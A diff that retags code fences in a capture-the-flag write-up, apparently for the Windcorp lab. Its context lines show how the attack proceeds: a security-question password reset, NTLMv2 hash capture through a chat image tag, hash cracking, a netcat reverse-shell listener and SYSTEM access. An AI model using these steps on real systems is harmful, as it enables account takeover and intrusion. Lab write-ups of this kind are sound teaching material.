@@ -38,7 +38,7 @@ This case connects account recovery, Windows directory delegation and scheduled 
 
 ## Attack Chain Overview
 
-```
+```text
 Nmap → Openfire XMPP + IIS on fire.windcorp.thm
   → Password reset form leaks vhost
   → Website scraping finds employee photo → pet name (Sparky)
@@ -77,7 +77,7 @@ nmap -sVC -p53,80,135,139,445,5222,5223,5269,5276,7777,9389,49676 $TARGET -oN se
 ```
 
 **Output**
-```
+```text
 PORT      STATE SERVICE       VERSION
 53/tcp    open  domain        Simple DNS Plus
 80/tcp    open  http          Microsoft IIS httpd 10.0
@@ -127,7 +127,7 @@ echo "$TARGET windcorp.thm fire.windcorp.thm" >> /etc/hosts
 
 Navigating to the main site and clicking the password reset link reveals a redirect to:
 
-```
+```text
 http://fire.windcorp.thm/reset.asp
 ```
 
@@ -141,7 +141,7 @@ dig @$TARGET windcorp.thm ANY
 ```
 
 **Output**
-```
+```text
 ; ANSWER SECTION:
 windcorp.thm.     600   IN  A    192.168.16.27
 windcorp.thm.     3600  IN  NS   fire.windcorp.thm.
@@ -174,7 +174,7 @@ No high-value paths found, but browsing the root page manually is more useful.
 The homepage lists employees, including a photo of **Lily Levesque** with her dog.
 Inspecting the image source in DevTools reveals the filename:
 
-```
+```text
 src="img/lilyleAndSparky.jpg"
 ```
 
@@ -188,7 +188,7 @@ Navigate to `http://fire.windcorp.thm/check.asp` and submit:
 - **Favourite pet name:** `Sparky`
 
 **Response:**
-```
+```text
 Your password has been reset to: ChangeMe#1234
 ```
 
@@ -202,7 +202,7 @@ grep -r "@fire.windcorp.thm" /tmp/windcorp --include="*.html" -h | grep -o '[a-z
 ```
 
 **Extracted emails:**
-```
+```text
 angrybird253@fire.windcorp.thm
 brownostrich284@fire.windcorp.thm
 buse@fire.windcorp.thm
@@ -235,7 +235,7 @@ netexec smb $TARGET -u lilyle -p 'ChangeMe#1234' --shares
 ```
 
 **Output**
-```
+```text
 SMB  10.129.179.230  445  FIRE  [*] Windows 10 / Server 2019 Build 17763 x64
                                     (name:FIRE) (domain:windcorp.thm)
                                     (signing:True) (SMBv1:None)
@@ -249,7 +249,7 @@ smbclient //$TARGET/Shared -U 'lilyle%ChangeMe#1234'
 ```
 
 **Output**
-```
+```text
 smb: \> dir
   Flag 1.txt        A       45  Fri May  1 15:32:36 2020
   spark_2_8_3.deb   A 29526628  Sat May 30 00:45:01 2020
@@ -269,7 +269,7 @@ smb: \> dir
 ```
 
 **Active users (recently accessed):**
-```
+```text
 buse            → Sun Jun  7 12:51:28 2026  ← ACTIVE
 goldencat416    → Sun Jun  7 13:51:05 2026  ← ACTIVE
 organicfish718  → Sun Jun  7 13:51:59 2026  ← ACTIVE
@@ -322,7 +322,7 @@ Open a chat with `buse@fire.windcorp.thm` and send the malicious image tag:
 When Spark on buse's machine pre-fetches the image, Responder intercepts the NTLM
 authentication handshake and captures the NTLMv2 hash:
 
-```
+```text
 [HTTP] NTLMv2 Client   : 10.129.179.230
 [HTTP] NTLMv2 Username : WINDCORP\buse
 [HTTP] NTLMv2 Hash     : buse::WINDCORP:6ea63dd58f11bdbf:9F4B44E85AADF9628CAE96D1CF0A7CED:0101...
@@ -337,7 +337,7 @@ john --format=netntlmv2 --wordlist=/usr/share/wordlists/rockyou.txt hash_ntlm.tx
 ```
 
 **Output**
-```
+```text
 buse:uzunLM+3131
 ```
 
@@ -392,7 +392,7 @@ user's password without knowing the current one.
 
 On the target, a scheduled PowerShell script runs periodically:
 
-```
+```text
 C:\scripts\checkservers.ps1
 C:\scripts\log.txt
 ```
@@ -467,7 +467,7 @@ rlwrap nc -lvnp 1337
 
 When the script fires, the shell executes as SYSTEM:
 
-```
+```bash
 whoami
 nt authority\system
 ```
